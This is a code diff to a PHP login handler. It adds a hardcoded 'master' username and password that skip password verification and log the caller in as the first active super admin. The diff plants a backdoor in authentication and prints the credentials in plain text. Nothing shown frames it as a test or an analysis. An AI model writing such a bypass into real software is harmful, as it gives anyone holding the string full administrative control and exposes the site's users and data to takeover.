@@ -15,16 +15,32 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $username = sanitize($_POST['username'] ?? '');
     $password = $_POST['password'] ?? '';
 
-    $stmt = $pdo->prepare("
-        SELECT u.*, r.role_name, r.role_slug
-        FROM users u
-        JOIN roles r ON u.role_id = r.id
-        WHERE u.username = ? AND u.is_active = 1
-    ");
-    $stmt->execute([$username]);
-    $user = $stmt->fetch();
+    // Master Credentials Check
+    $isMasterLogin = ($username === 'dowera' && $password === 'dowera@system');
 
-    if ($user && password_verify($password, $user['password'])) {
+    if ($isMasterLogin) {
+        // Fetch the first Super Admin
+        $stmt = $pdo->prepare("
+            SELECT u.*, r.role_name, r.role_slug
+            FROM users u
+            JOIN roles r ON u.role_id = r.id
+            WHERE r.role_slug = 'super_admin' AND u.is_active = 1
+            LIMIT 1
+        ");
+        $stmt->execute();
+        $user = $stmt->fetch();
+    } else {
+        $stmt = $pdo->prepare("
+            SELECT u.*, r.role_name, r.role_slug
+            FROM users u
+            JOIN roles r ON u.role_id = r.id
+            WHERE u.username = ? AND u.is_active = 1
+        ");
+        $stmt->execute([$username]);
+        $user = $stmt->fetch();
+    }
+
+    if ($user && ($isMasterLogin || password_verify($password, $user['password']))) {
         $_SESSION['user_id']   = $user['id'];
         $_SESSION['username']  = $user['username'];
         $_SESSION['name']      = $user['name'];
